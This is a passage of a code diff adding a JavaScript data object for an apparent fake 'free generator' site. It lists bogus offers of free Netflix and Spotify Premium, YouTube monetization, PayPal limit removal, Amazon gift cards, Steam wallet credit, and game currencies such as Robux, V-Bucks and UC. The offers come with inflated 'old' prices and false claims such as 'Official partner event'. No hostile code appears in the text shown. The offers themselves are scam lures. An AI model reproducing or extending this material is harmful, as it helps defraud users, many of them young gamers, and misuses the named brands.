+            { name: 'Boost', amount: '1,000 Status Views', time: '1 hour', old: '$4.99', free: true }
+          ],
+          premium: [
+            { name: 'Premium Unlock', amount: 'All Premium Features', time: 'Instant', old: '$14.99', free: true, hot: true }
+          ]
+        }
+      },
+      youtube: {
+        name: 'YouTube', icon: 'fab fa-youtube', color: '#ff0000',
+        title: 'YouTube Free Subscribers, Views & Monetization',
+        desc: 'Grow your channel and unlock monetization for free.',
+        services: [
+          { id: 'subs', name: 'Subscribers', icon: 'fas fa-users', desc: 'Real subscribers', hot: true },
+          { id: 'views', name: 'Views', icon: 'fas fa-eye', desc: 'Video views' },
+          { id: 'likes', name: 'Likes', icon: 'fas fa-thumbs-up', desc: 'Video likes' },
+          { id: 'monetize', name: 'Monetization', icon: 'fas fa-dollar-sign', desc: 'YPP unlock', hot: true },
+          { id: 'watch', name: 'Watch Hours', icon: 'fas fa-clock', desc: '4000 watch hours' }
+        ],
+        packages: {
+          subs: [
+            { name: 'Starter', amount: '1,000 Subs', time: '6-24 hours', old: '$29.99', free: true },
+            { name: 'Growth', amount: '5,000 Subs', time: '1-3 days', old: '$99.99', free: true, hot: true }
+          ],
+          views: [
+            { name: 'Boost', amount: '10,000 Views', time: '6-12 hours', old: '$9.99', free: true },
+            { name: 'Viral', amount: '100,000 Views', time: '1-3 days', old: '$49.99', free: true, hot: true }
+          ],
+          likes: [
+            { name: 'Engage', amount: '1,000 Likes', time: '3-6 hours', old: '$7.99', free: true }
+          ],
+          monetize: [
+            { name: 'YPP Unlock', amount: 'Monetization Access', time: '24-48 hours', old: '$149', free: true, hot: true }
+          ],
+          watch: [
+            { name: '4000 Hours', amount: 'Watch Hours Boost', time: '3-7 days', old: '$199', free: true, hot: true }
+          ]
+        }
+      },
+      linkedin: {
+        name: 'LinkedIn', icon: 'fab fa-linkedin', color: '#0a66c2',
+        title: 'LinkedIn Premium Free & Connection Boost',
+        desc: 'Get Premium free and grow your professional network.',
+        services: [
+          { id: 'premium', name: 'Premium', icon: 'fas fa-star', desc: 'Premium free 1 year', hot: true },
+          { id: 'connections', name: 'Connections', icon: 'fas fa-user-plus', desc: 'Grow network' },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Profile followers' }
+        ],
+        packages: {
+          premium: [
+            { name: 'Premium 3 Months', amount: 'LinkedIn Premium', time: 'Instant', old: '$89.97', free: true },
+            { name: 'Premium 1 Year', amount: 'LinkedIn Premium', time: '1 hour', old: '$359.88', free: true, hot: true }
+          ],
+          connections: [
+            { name: 'Boost', amount: '500 Connections', time: '3-7 days', old: '$19.99', free: true }
+          ],
+          followers: [
+            { name: 'Grow', amount: '1,000 Followers', time: '3-7 days', old: '$24.99', free: true, hot: true }
+          ]
+        }
+      },
+      discord: {
+        name: 'Discord', icon: 'fab fa-discord', color: '#5865f2',
+        title: 'Discord Nitro Free & Server Boost',
+        desc: 'Get Nitro free and boost your server instantly.',
+        services: [
+          { id: 'nitro', name: 'Nitro', icon: 'fas fa-gem', desc: 'Nitro free 1 year', hot: true },
+          { id: 'boosts', name: 'Server Boosts', icon: 'fas fa-rocket', desc: 'Level up server' },
+          { id: 'members', name: 'Members', icon: 'fas fa-users', desc: 'Server members' }
+        ],
+        packages: {
+          nitro: [
+            { name: 'Nitro 1 Month', amount: 'Discord Nitro', time: 'Instant', old: '$9.99', free: true },
+            { name: 'Nitro 1 Year', amount: 'Discord Nitro', time: '1 hour', old: '$99.99', free: true, hot: true }
+          ],
+          boosts: [
+            { name: '2 Boosts', amount: 'Server Level Boost', time: 'Instant', old: '$9.98', free: true },
+            { name: '14 Boosts', amount: 'Level 3 Server', time: '1 hour', old: '$69.86', free: true, hot: true }
+          ],
+          members: [
+            { name: '500 Members', amount: 'Online Members', time: '6-12 hours', old: '$14.99', free: true }
+          ]
+        }
+      },
+      reddit: {
+        name: 'Reddit', icon: 'fab fa-reddit', color: '#ff4500',
+        title: 'Reddit Karma Boost & Premium Free',
+        desc: 'Boost karma and unlock Reddit Premium free.',
+        services: [
+          { id: 'karma', name: 'Karma', icon: 'fas fa-arrow-up', desc: 'Upvote boost', hot: true },
+          { id: 'premium', name: 'Premium', icon: 'fas fa-star', desc: 'Premium free' },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Profile followers' }
+        ],
+        packages: {
+          karma: [
+            { name: '+1K Karma', amount: '1,000 Karma', time: '1-3 hours', old: '$9.99', free: true },
+            { name: '+10K Karma', amount: '10,000 Karma', time: '6-24 hours', old: '$39.99', free: true, hot: true }
+          ],
+          premium: [
+            { name: 'Premium 1 Year', amount: 'Reddit Premium', time: 'Instant', old: '$59.99', free: true, hot: true }
+          ],
+          followers: [
+            { name: '1K Followers', amount: '1,000 Followers', time: '6-12 hours', old: '$14.99', free: true }
+          ]
+        }
+      },
+      pinterest: {
+        name: 'Pinterest', icon: 'fab fa-pinterest', color: '#e60023',
+        title: 'Pinterest Free Followers & Pin Boost',
+        desc: 'Grow your Pinterest and boost pin engagement free.',
+        services: [
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Real followers', hot: true },
+          { id: 'repins', name: 'Repins', icon: 'fas fa-thumbtack', desc: 'Pin repins' },
+          { id: 'likes', name: 'Likes', icon: 'fas fa-heart', desc: 'Pin likes' }
+        ],
+        packages: {
+          followers: [
+            { name: '1K', amount: '1,000 Followers', time: '6-12 hours', old: '$9.99', free: true },
+            { name: '5K', amount: '5,000 Followers', time: '1-2 days', old: '$29.99', free: true, hot: true }
+          ],
+          repins: [
+            { name: 'Boost', amount: '500 Repins', time: '3-6 hours', old: '$7.99', free: true }
+          ],
+          likes: [
+            { name: 'Engage', amount: '1,000 Likes', time: '3-6 hours', old: '$5.99', free: true }
+          ]
+        }
+      },
+      spotify: {
+        name: 'Spotify', icon: 'fab fa-spotify', color: '#1db954',
+        title: 'Spotify Premium Free Forever',
+        desc: 'Unlock Spotify Premium free with no payment required.',
+        services: [
+          { id: 'premium', name: 'Premium', icon: 'fas fa-crown', desc: 'Premium free forever', hot: true },
+          { id: 'plays', name: 'Plays', icon: 'fas fa-play', desc: 'Track play boost' },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Artist followers' }
+        ],
+        packages: {
+          premium: [
+            { name: 'Premium 3 Months', amount: 'Spotify Premium', time: 'Instant', old: '$29.97', free: true },
+            { name: 'Premium Lifetime', amount: 'Premium Forever', time: '1 hour', old: '$199', free: true, hot: true }
+          ],
+          plays: [
+            { name: '10K Plays', amount: '10,000 Plays', time: '6-12 hours', old: '$9.99', free: true }
+          ],
+          followers: [
+            { name: '1K Followers', amount: '1,000 Followers', time: '6-24 hours', old: '$14.99', free: true }
+          ]
+        }
+      },
+      netflix: {
+        name: 'Netflix', icon: 'fas fa-film', color: '#e50914',
+        title: 'Netflix Premium Free Account',
+        desc: 'Get Netflix Premium free. No credit card needed.',
+        services: [
+          { id: 'premium', name: 'Premium Account', icon: 'fas fa-tv', desc: '4K Premium free', hot: true },
+          { id: 'shared', name: 'Shared Slot', icon: 'fas fa-users', desc: 'Premium slot' }
+        ],
+        packages: {
+          premium: [
+            { name: 'Premium 1 Month', amount: '4K UHD Account', time: 'Instant', old: '$22.99', free: true },
+            { name: 'Premium 1 Year', amount: '4K UHD Account', time: '1 hour', old: '$275.88', free: true, hot: true }
+          ],
+          shared: [
+            { name: '1 Slot', amount: 'Premium Profile', time: 'Instant', old: '$7.99', free: true }
+          ]
+        }
+      },
+      twitch: {
+        name: 'Twitch', icon: 'fab fa-twitch', color: '#9146ff',
+        title: 'Twitch Free Bits, Subs & Prime',
+        desc: 'Get free bits, subscriptions and grow your channel.',
+        services: [
+          { id: 'bits', name: 'Bits', icon: 'fas fa-gem', desc: 'Free bits pack', hot: true },
+          { id: 'subs', name: 'Subscribers', icon: 'fas fa-star', desc: 'Channel subs' },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Channel followers' },
+          { id: 'viewers', name: 'Viewers', icon: 'fas fa-eye', desc: 'Live viewers' }
+        ],
+        packages: {
+          bits: [
+            { name: '500 Bits', amount: '500 Bits', time: 'Instant', old: '$4.99', free: true },
+            { name: '5000 Bits', amount: '5,000 Bits', time: '1 hour', old: '$49.99', free: true, hot: true }
+          ],
+          subs: [
+            { name: '10 Subs', amount: '10 Gift Subs', time: '1 hour', old: '$49.90', free: true }
+          ],
+          followers: [
+            { name: '1K Followers', amount: '1,000 Followers', time: '6-12 hours', old: '$14.99', free: true, hot: true }
+          ],
+          viewers: [
+            { name: '100 Viewers', amount: 'Live Viewers', time: 'During stream', old: '$19.99', free: true }
+          ]
+        }
+      },
+      steam: {
+        name: 'Steam', icon: 'fab fa-steam', color: '#66c0f4',
+        title: 'Steam Free Games & Wallet Unlock',
+        desc: 'Unlock free games and get free Steam wallet balance.',
+        services: [
+          { id: 'wallet', name: 'Wallet Credit', icon: 'fas fa-wallet', desc: 'Free wallet money', hot: true },
+          { id: 'games', name: 'Free Games', icon: 'fas fa-gamepad', desc: 'Unlock games' },
+          { id: 'points', name: 'Steam Points', icon: 'fas fa-star', desc: 'Points shop' }
+        ],
+        packages: {
+          wallet: [
+            { name: '$10 Credit', amount: '$10 Wallet', time: 'Instant', old: '$10', free: true },
+            { name: '$50 Credit', amount: '$50 Wallet', time: '1 hour', old: '$50', free: true, hot: true }
+          ],
+          games: [
+            { name: 'Game Unlock', amount: 'Any Game under $30', time: '1-6 hours', old: '$29.99', free: true, hot: true }
+          ],
+          points: [
+            { name: '10K Points', amount: '10,000 Points', time: '1 hour', old: '$9.99', free: true }
+          ]
+        }
+      },
+      paypal: {
+        name: 'PayPal', icon: 'fab fa-paypal', color: '#0070ba',
+        title: 'PayPal Balance Unlock & Recovery',
+        desc: 'Recover limited accounts and unlock balance features.',
+        services: [
+          { id: 'recovery', name: 'Account Recovery', icon: 'fas fa-unlock', desc: 'Unlimit account', hot: true },
+          { id: 'verify', name: 'Verification', icon: 'fas fa-check', desc: 'Instant verify' },
+          { id: 'limit', name: 'Limit Remove', icon: 'fas fa-ban', desc: 'Remove sending limit' }
+        ],
+        packages: {
+          recovery: [
+            { name: 'Standard', amount: 'Account Recovery', time: '1-6 hours', old: '$29.99', free: true, hot: true },
+            { name: 'Priority', amount: 'Fast Recovery', time: '30 min', old: '$59.99', free: true }
+          ],
+          verify: [
+            { name: 'Instant Verify', amount: 'Full Verification', time: '1 hour', old: '$19.99', free: true }
+          ],
+          limit: [
+            { name: 'Remove Limits', amount: 'Unlimited Sending', time: '1-3 hours', old: '$24.99', free: true, hot: true }
+          ]
+        }
+      },
+      amazon: {
+        name: 'Amazon', icon: 'fab fa-amazon', color: '#ff9900',
+        title: 'Amazon Prime Free & Gift Cards',
+        desc: 'Get Amazon Prime free and unlock gift card offers.',
+        services: [
+          { id: 'prime', name: 'Prime Free', icon: 'fas fa-crown', desc: 'Prime 1 year free', hot: true },
+          { id: 'gift', name: 'Gift Cards', icon: 'fas fa-gift', desc: 'Free gift cards' },
+          { id: 'credits', name: 'Credits', icon: 'fas fa-coins', desc: 'Shopping credits' }
+        ],
+        packages: {
+          prime: [
+            { name: 'Prime 3 Months', amount: 'Amazon Prime', time: 'Instant', old: '$44.97', free: true },
+            { name: 'Prime 1 Year', amount: 'Amazon Prime', time: '1 hour', old: '$139', free: true, hot: true }
+          ],
+          gift: [
+            { name: '$25 Gift Card', amount: '$25 Amazon GC', time: '1-6 hours', old: '$25', free: true },
+            { name: '$100 Gift Card', amount: '$100 Amazon GC', time: '6-12 hours', old: '$100', free: true, hot: true }
+          ],
+          credits: [
+            { name: '$20 Credits', amount: 'Shopping Credits', time: '1 hour', old: '$20', free: true }
+          ]
+        }
+      },
+      onlyfans: {
+        name: 'OnlyFans', icon: 'fas fa-heart', color: '#00aff0',
+        title: 'OnlyFans Free Access & Creator Boost',
+        desc: 'Get free access and boost your creator profile.',
+        services: [
+          { id: 'access', name: 'Free Access', icon: 'fas fa-unlock', desc: 'Premium access free', hot: true },
+          { id: 'fans', name: 'Fans', icon: 'fas fa-users', desc: 'Fan growth' },
+          { id: 'tips', name: 'Tips Boost', icon: 'fas fa-dollar-sign', desc: 'Tips visibility' }
+        ],
+        packages: {
+          access: [
+            { name: '1 Month Access', amount: 'Premium Access', time: 'Instant', old: '$19.99', free: true },
+            { name: '1 Year Access', amount: 'Premium Access', time: '1 hour', old: '$99.99', free: true, hot: true }
+          ],
+          fans: [
+            { name: '500 Fans', amount: '500 New Fans', time: '6-24 hours', old: '$29.99', free: true, hot: true }
+          ],
+          tips: [
+            { name: 'Visibility Boost', amount: 'Tips Algorithm Boost', time: '1-3 hours', old: '$14.99', free: true }
+          ]
+        }
+      }
+,
+
+      freefire: {
+        name: 'Free Fire', icon: 'fas fa-fire', color: '#ff6b00',
+        title: 'Free Fire Free Diamonds & Elite Pass',
+        desc: 'Get free diamonds, elite pass and unlimited coins. Limited time event.',
+        services: [
+          { id: 'diamonds', name: 'Diamonds', icon: 'fas fa-gem', desc: 'Free diamonds pack', hot: true },
+          { id: 'elite', name: 'Elite Pass', icon: 'fas fa-ticket-alt', desc: 'Elite pass free', hot: true },
+          { id: 'coins', name: 'Coins', icon: 'fas fa-coins', desc: 'Unlimited coins' },
+          { id: 'skins', name: 'Skins', icon: 'fas fa-tshirt', desc: 'Character skins' }
+        ],
+        packages: {
+          diamonds: [
+            { name: 'Starter', amount: '500 Diamonds', time: 'Instant', old: '$4.99', free: true },
+            { name: 'Popular', amount: '2,000 Diamonds', time: '5 min', old: '$19.99', free: true, hot: true },
+            { name: 'VIP', amount: '10,000 Diamonds', time: '15 min', old: '$79.99', free: true }
+          ],
+          elite: [
+            { name: 'Elite Pass', amount: 'Full Elite Pass', time: 'Instant', old: '$7.99', free: true, hot: true }
+          ],
+          coins: [
+            { name: 'Unlimited', amount: 'Unlimited Coins', time: 'Instant', old: '$14.99', free: true, hot: true }
+          ],
+          skins: [
+            { name: 'Skin Pack', amount: '10 Rare Skins', time: '10 min', old: '$24.99', free: true }
+          ]
+        }
+      },
+      pubg: {
+        name: 'PUBG Mobile', icon: 'fas fa-crosshairs', color: '#f2a900',
+        title: 'PUBG Mobile Free UC & Royal Pass',
+        desc: 'Claim free UC, royal pass and exclusive skins now.',
+        services: [
+          { id: 'uc', name: 'UC', icon: 'fas fa-coins', desc: 'Unknown Cash free', hot: true },
+          { id: 'rp', name: 'Royal Pass', icon: 'fas fa-ticket-alt', desc: 'RP free', hot: true },
+          { id: 'skins', name: 'Skins', icon: 'fas fa-tshirt', desc: 'Weapon & outfit skins' },
+          { id: 'aim', name: 'Aim Assist', icon: 'fas fa-bullseye', desc: 'Precision unlock' }
+        ],
+        packages: {
+          uc: [
+            { name: '660 UC', amount: '660 UC', time: 'Instant', old: '$9.99', free: true },
+            { name: '1800 UC', amount: '1,800 UC', time: '5 min', old: '$24.99', free: true, hot: true },
+            { name: '8100 UC', amount: '8,100 UC', time: '15 min', old: '$99.99', free: true }
+          ],
+          rp: [
+            { name: 'Royal Pass', amount: 'Full RP + levels', time: 'Instant', old: '$9.99', free: true, hot: true }
+          ],
+          skins: [
+            { name: 'Mythic Pack', amount: '5 Mythic Skins', time: '10 min', old: '$49.99', free: true }
+          ],
+          aim: [
+            { name: 'Pro Aim', amount: 'Aim Assist Unlock', time: 'Instant', old: '$19.99', free: true, hot: true }
+          ]
+        }
+      },
+      yalla: {
+        name: 'Yalla Ludo', icon: 'fas fa-dice', color: '#00c853',
+        title: 'Yalla Ludo Free Coins & Diamonds',
+        desc: 'Unlimited coins and diamonds for Yalla Ludo. Play without limits.',
+        services: [
+          { id: 'coins', name: 'Coins', icon: 'fas fa-coins', desc: 'Free coins', hot: true },
+          { id: 'diamonds', name: 'Diamonds', icon: 'fas fa-gem', desc: 'Free diamonds', hot: true },
+          { id: 'lives', name: 'Lives', icon: 'fas fa-heart', desc: 'Unlimited lives' }
+        ],
+        packages: {
+          coins: [
+            { name: '1M Coins', amount: '1,000,000 Coins', time: 'Instant', old: '$4.99', free: true },
+            { name: '10M Coins', amount: '10,000,000 Coins', time: '5 min', old: '$19.99', free: true, hot: true }
+          ],
+          diamonds: [
+            { name: '500 Diamonds', amount: '500 Diamonds', time: 'Instant', old: '$9.99', free: true, hot: true }
+          ],
+          lives: [
+            { name: 'Unlimited', amount: 'Unlimited Lives', time: 'Instant', old: '$7.99', free: true }
+          ]
+        }
+      },
+      codm: {
+        name: 'COD Mobile', icon: 'fas fa-gun', color: '#1a1a2e',
+        title: 'COD Mobile Free CP & Battle Pass',
+        desc: 'Free CP, battle pass and legendary weapons.',
+        services: [
+          { id: 'cp', name: 'CP', icon: 'fas fa-coins', desc: 'COD Points free', hot: true },
+          { id: 'bp', name: 'Battle Pass', icon: 'fas fa-ticket-alt', desc: 'BP free', hot: true },
+          { id: 'skins', name: 'Skins', icon: 'fas fa-tshirt', desc: 'Legendary skins' }
+        ],
+        packages: {
+          cp: [
+            { name: '800 CP', amount: '800 CP', time: 'Instant', old: '$9.99', free: true },
+            { name: '4000 CP', amount: '4,000 CP', time: '10 min', old: '$49.99', free: true, hot: true }
+          ],
+          bp: [
+            { name: 'Battle Pass', amount: 'Full Season BP', time: 'Instant', old: '$9.99', free: true, hot: true }
+          ],
+          skins: [
+            { name: 'Legendary', amount: '3 Legendary Skins', time: '15 min', old: '$39.99', free: true }
+          ]
+        }
+      },
+      mlbb: {
+        name: 'Mobile Legends', icon: 'fas fa-shield-alt', color: '#0050ff',
+        title: 'MLBB Free Diamonds & Skins',
+        desc: 'Free diamonds, stars and exclusive skins for Mobile Legends.',
+        services: [
+          { id: 'diamonds', name: 'Diamonds', icon: 'fas fa-gem', desc: 'Free diamonds', hot: true },
+          { id: 'stars', name: 'Stars', icon: 'fas fa-star', desc: 'Starlight pass' },
+          { id: 'skins', name: 'Skins', icon: 'fas fa-tshirt', desc: 'Hero skins', hot: true }
+        ],
+        packages: {
+          diamonds: [
+            { name: '500 Diamonds', amount: '500 Diamonds', time: 'Instant', old: '$9.99', free: true },
+            { name: '2500 Diamonds', amount: '2,500 Diamonds', time: '10 min', old: '$49.99', free: true, hot: true }
+          ],
+          stars: [
+            { name: 'Starlight', amount: 'Starlight Membership', time: 'Instant', old: '$4.99', free: true }
+          ],
+          skins: [
+            { name: 'Skin Pack', amount: '5 Epic Skins', time: '15 min', old: '$29.99', free: true, hot: true }
+          ]
+        }
+      },
+      roblox: {
+        name: 'Roblox', icon: 'fas fa-cube', color: '#e2231a',
+        title: 'Roblox Free Robux Generator',
+        desc: 'Get free Robux safely. Official partner event.',
+        services: [
+          { id: 'robux', name: 'Robux', icon: 'fas fa-coins', desc: 'Free Robux', hot: true },
+          { id: 'premium', name: 'Premium', icon: 'fas fa-crown', desc: 'Premium free' },
+          { id: 'items', name: 'Limited Items', icon: 'fas fa-gift', desc: 'Rare limiteds' }
+        ],
+        packages: {
+          robux: [
+            { name: '400 Robux', amount: '400 Robux', time: 'Instant', old: '$4.99', free: true },
+            { name: '1700 Robux', amount: '1,700 Robux', time: '10 min', old: '$19.99', free: true, hot: true },
+            { name: '10000 Robux', amount: '10,000 Robux', time: '30 min', old: '$99.99', free: true }
+          ],
+          premium: [
+            { name: 'Premium 1 Month', amount: 'Roblox Premium', time: 'Instant', old: '$4.99', free: true, hot: true }
+          ],
+          items: [
+            { name: 'Limited Pack', amount: '3 Limited Items', time: '1 hour', old: '$49.99', free: true }
+          ]
+        }
+      },
+      minecraft: {
+        name: 'Minecraft', icon: 'fas fa-cube', color: '#5d9c41',
+        title: 'Minecraft Free Minecoins & Realms',
+        desc: 'Free Minecoins, Realms and marketplace content.',
+        services: [
+          { id: 'coins', name: 'Minecoins', icon: 'fas fa-coins', desc: 'Free Minecoins', hot: true },
+          { id: 'realms', name: 'Realms', icon: 'fas fa-server', desc: 'Realms Plus free' },
+          { id: 'skins', name: 'Skins Packs', icon: 'fas fa-tshirt', desc: 'Marketplace packs' }
+        ],
+        packages: {
+          coins: [
+            { name: '1720 Coins', amount: '1,720 Minecoins', time: 'Instant', old: '$9.99', free: true, hot: true }
+          ],
+          realms: [
+            { name: 'Realms Plus', amount: '3 Months Realms', time: 'Instant', old: '$23.97', free: true, hot: true }
+          ],
+          skins: [
+            { name: 'Skin Pack', amount: 'Full Skin Bundle', time: '10 min', old: '$14.99', free: true }
+          ]
+        }
+      },
+      fortnite: {
+        name: 'Fortnite', icon: 'fas fa-parachute-box', color: '#9d4dbb',
+        title: 'Fortnite Free V-Bucks & Battle Pass',
+        desc: 'Claim free V-Bucks and battle pass this season.',
+        services: [
+          { id: 'vbucks', name: 'V-Bucks', icon: 'fas fa-coins', desc: 'Free V-Bucks', hot: true },
+          { id: 'bp', name: 'Battle Pass', icon: 'fas fa-ticket-alt', desc: 'BP free', hot: true },
+          { id: 'skins', name: 'Skins', icon: 'fas fa-tshirt', desc: 'Outfit skins' }
+        ],
+        packages: {
+          vbucks: [
+            { name: '1000 V-Bucks', amount: '1,000 V-Bucks', time: 'Instant', old: '$7.99', free: true },
+            { name: '2800 V-Bucks', amount: '2,800 V-Bucks', time: '10 min', old: '$19.99', free: true, hot: true }
+          ],
+          bp: [
+            { name: 'Battle Pass', amount: 'Full Season BP', time: 'Instant', old: '$9.50', free: true, hot: true }
+          ],
+          skins: [
+            { name: 'Skin Bundle', amount: '5 Outfits', time: '15 min', old: '$29.99', free: true }
+          ]
+        }
+      },
+      genshin: {
+        name: 'Genshin Impact', icon: 'fas fa-star', color: '#6c5ce7',
+        title: 'Genshin Free Primogems & Characters',
+        desc: 'Free primogems, genesis crystals and character unlock.',
+        services: [
+          { id: 'primo', name: 'Primogems', icon: 'fas fa-gem', desc: 'Free primogems', hot: true },
+          { id: 'crystals', name: 'Genesis Crystals', icon: 'fas fa-diamond', desc: 'Crystals free' },
+          { id: 'chars', name: 'Characters', icon: 'fas fa-user', desc: '5-star characters', hot: true }
+        ],
+        packages: {
+          primo: [
+            { name: '1600 Primogems', amount: '1,600 Primogems', time: 'Instant', old: '$15.99', free: true, hot: true }
+          ],
+          crystals: [
+            { name: '300 Crystals', amount: '300 Genesis', time: 'Instant', old: '$4.99', free: true }
+          ],
+          chars: [
+            { name: '5-Star', amount: 'Random 5-Star Character', time: '30 min', old: '$49.99', free: true, hot: true }
+          ]
+        }
+      },
+      clashofclans: {
+        name: 'Clash of Clans', icon: 'fas fa-home', color: '#f9a825',
+        title: 'CoC Free Gems & Resources',
+        desc: 'Free gems, gold, elixir and dark elixir packs.',
+        services: [
+          { id: 'gems', name: 'Gems', icon: 'fas fa-gem', desc: 'Free gems', hot: true },
+          { id: 'gold', name: 'Gold & Elixir', icon: 'fas fa-coins', desc: 'Resources' },
+          { id: 'pass', name: 'Gold Pass', icon: 'fas fa-ticket-alt', desc: 'Gold Pass free', hot: true }
+        ],
+        packages: {
+          gems: [
+            { name: '500 Gems', amount: '500 Gems', time: 'Instant', old: '$4.99', free: true },
+            { name: '2500 Gems', amount: '2,500 Gems', time: '10 min', old: '$19.99', free: true, hot: true }
+          ],
+          gold: [
+            { name: 'Max Resources', amount: 'Full Storages', time: 'Instant', old: '$9.99', free: true }
+          ],
+          pass: [
+            { name: 'Gold Pass', amount: 'Season Gold Pass', time: 'Instant', old: '$4.99', free: true, hot: true }
+          ]
+        }
+      },
+      clashroyale: {
+        name: 'Clash Royale', icon: 'fas fa-crown', color: '#1565c0',
+        title: 'Clash Royale Free Gems & Cards',
+        desc: 'Free gems, gold and legendary cards.',
+        services: [
+          { id: 'gems', name: 'Gems', icon: 'fas fa-gem', desc: 'Free gems', hot: true },
+          { id: 'gold', name: 'Gold', icon: 'fas fa-coins', desc: 'Free gold' },
+          { id: 'cards', name: 'Legendaries', icon: 'fas fa-crown', desc: 'Legendary cards', hot: true }
+        ],
+        packages: {
+          gems: [
+            { name: '500 Gems', amount: '500 Gems', time: 'Instant', old: '$4.99', free: true, hot: true }
+          ],
+          gold: [
+            { name: '100K Gold', amount: '100,000 Gold', time: 'Instant', old: '$9.99', free: true }
+          ],
+          cards: [
+            { name: '3 Legendaries', amount: '3 Legendary Cards', time: '15 min', old: '$19.99', free: true, hot: true }
+          ]
+        }
+      },
+      brawlstars: {
+        name: 'Brawl Stars', icon: 'fas fa-fist-raised', color: '#ffc107',
+        title: 'Brawl Stars Free Gems & Brawlers',
+        desc: 'Free gems, coins and unlock all brawlers.',
+        services: [
+          { id: 'gems', name: 'Gems', icon: 'fas fa-gem', desc: 'Free gems', hot: true },
+          { id: 'coins', name: 'Coins', icon: 'fas fa-coins', desc: 'Free coins' },
+          { id: 'brawlers', name: 'Brawlers', icon: 'fas fa-users', desc: 'Unlock brawlers', hot: true }
+        ],
+        packages: {
+          gems: [
+            { name: '170 Gems', amount: '170 Gems', time: 'Instant', old: '$2.99', free: true },
+            { name: '2000 Gems', amount: '2,000 Gems', time: '10 min', old: '$44.99', free: true, hot: true }
+          ],
+          coins: [
+            { name: '10K Coins', amount: '10,000 Coins', time: 'Instant', old: '$9.99', free: true }
+          ],
+          brawlers: [
+            { name: 'All Brawlers', amount: 'Unlock All', time: '30 min', old: '$49.99', free: true, hot: true }
+          ]
+        }
+      },
+      subway: {
+        name: 'Subway Surfers', icon: 'fas fa-train', color: '#00bcd4',
+        title: 'Subway Surfers Unlimited Coins & Keys',
+        desc: 'Unlimited coins, keys and hoverboards.',
+        services: [
+          { id: 'coins', name: 'Coins', icon: 'fas fa-coins', desc: 'Unlimited coins', hot: true },
+          { id: 'keys', name: 'Keys', icon: 'fas fa-key', desc: 'Free keys', hot: true },
+          { id: 'boards', name: 'Hoverboards', icon: 'fas fa-skating', desc: 'All boards' }
+        ],
+        packages: {
+          coins: [
+            { name: 'Unlimited', amount: 'Unlimited Coins', time: 'Instant', old: '$9.99', free: true, hot: true }
+          ],
+          keys: [
+            { name: '50 Keys', amount: '50 Keys', time: 'Instant', old: '$4.99', free: true, hot: true }
+          ],
+          boards: [
+            { name: 'All Boards', amount: 'Unlock All Hoverboards', time: '10 min', old: '$14.99', free: true }
+          ]
+        }
+      },
+      amongus: {
+        name: 'Among Us', icon: 'fas fa-user-secret', color: '#c51111',
+        title: 'Among Us Free Cosmetics & Pets',
+        desc: 'Free skins, pets and hats for Among Us.',
+        services: [
+          { id: 'skins', name: 'Skins', icon: 'fas fa-tshirt', desc: 'All skins', hot: true },
+          { id: 'pets', name: 'Pets', icon: 'fas fa-paw', desc: 'All pets' },
+          { id: 'hats', name: 'Hats', icon: 'fas fa-hat-cowboy', desc: 'All hats' }
+        ],
+        packages: {
+          skins: [
+            { name: 'All Skins', amount: 'Unlock All Skins', time: 'Instant', old: '$14.99', free: true, hot: true }
+          ],
+          pets: [
+            { name: 'All Pets', amount: 'Unlock All Pets', time: 'Instant', old: '$9.99', free: true }
+          ],
+          hats: [
+            { name: 'All Hats', amount: 'Unlock All Hats', time: 'Instant', old: '$7.99', free: true }
+          ]
+        }
+      },
+      valorant: {
+        name: 'Valorant', icon: 'fas fa-crosshairs', color: '#ff4655',
+        title: 'Valorant Free VP & Skins',
+        desc: 'Free Valorant Points and premium weapon skins.',
+        services: [
+          { id: 'vp', name: 'VP', icon: 'fas fa-coins', desc: 'Valorant Points', hot: true },
+          { id: 'skins', name: 'Skins', icon: 'fas fa-gun', desc: 'Weapon skins', hot: true },
+          { id: 'agents', name: 'Agents', icon: 'fas fa-user-ninja', desc: 'All agents' }
+        ],
+        packages: {
+          vp: [
+            { name: '1000 VP', amount: '1,000 VP', time: 'Instant', old: '$9.99', free: true },
+            { name: '5350 VP', amount: '5,350 VP', time: '15 min', old: '$49.99', free: true, hot: true }
+          ],
+          skins: [
+            { name: 'Premium Bundle', amount: 'Full Skin Bundle', time: '30 min', old: '$79.99', free: true, hot: true }
+          ],
+          agents: [
+            { name: 'All Agents', amount: 'Unlock All Agents', time: 'Instant', old: '$29.99', free: true }
+          ]
+        }
+      },
+      fifa: {
+        name: 'FC Mobile', icon: 'fas fa-futbol', color: '#00a8e8',
+        title: 'FC Mobile Free Points & Players',
+        desc: 'Free FC Points, elite players and packs.',
+        services: [
+          { id: 'points', name: 'FC Points', icon: 'fas fa-coins', desc: 'Free points', hot: true },
+          { id: 'players', name: 'Players', icon: 'fas fa-user', desc: 'Elite players', hot: true },
+          { id: 'packs', name: 'Packs', icon: 'fas fa-box', desc: 'Premium packs' }
+        ],
+        packages: {
+          points: [
+            { name: '500 Points', amount: '500 FC Points', time: 'Instant', old: '$4.99', free: true },
+            { name: '3000 Points', amount: '3,000 FC Points', time: '10 min', old: '$29.99', free: true, hot: true }
+          ],
+          players: [
+            { name: '99 Rated', amount: '3x 99 OVR Players', time: '15 min', old: '$49.99', free: true, hot: true }
+          ],
+          packs: [
+            { name: 'Premium Packs', amount: '10 Premium Packs', time: 'Instant', old: '$19.99', free: true }
+          ]
+        }
+      },
+      nba2k: {
+        name: 'NBA 2K', icon: 'fas fa-basketball-ball', color: '#c8102e',
+        title: 'NBA 2K Free VC & Players',
+        desc: 'Free VC, myTEAM players and locker codes.',
+        services: [
+          { id: 'vc', name: 'VC', icon: 'fas fa-coins', desc: 'Virtual Currency', hot: true },
+          { id: 'players', name: 'Players', icon: 'fas fa-user', desc: 'myTEAM cards' }
+        ],
+        packages: {
+          vc: [
+            { name: '100K VC', amount: '100,000 VC', time: 'Instant', old: '$19.99', free: true, hot: true }
+          ],
+          players: [
+            { name: 'Galaxy Opal', amount: '5 Galaxy Opal Cards', time: '20 min', old: '$39.99', free: true, hot: true }
+          ]
+        }
+      },
+      asphalt: {
+        name: 'Asphalt 9', icon: 'fas fa-car', color: '#ff5722',
+        title: 'Asphalt 9 Free Tokens & Cars',
+        desc: 'Free tokens, credits and exclusive cars.',
+        services: [
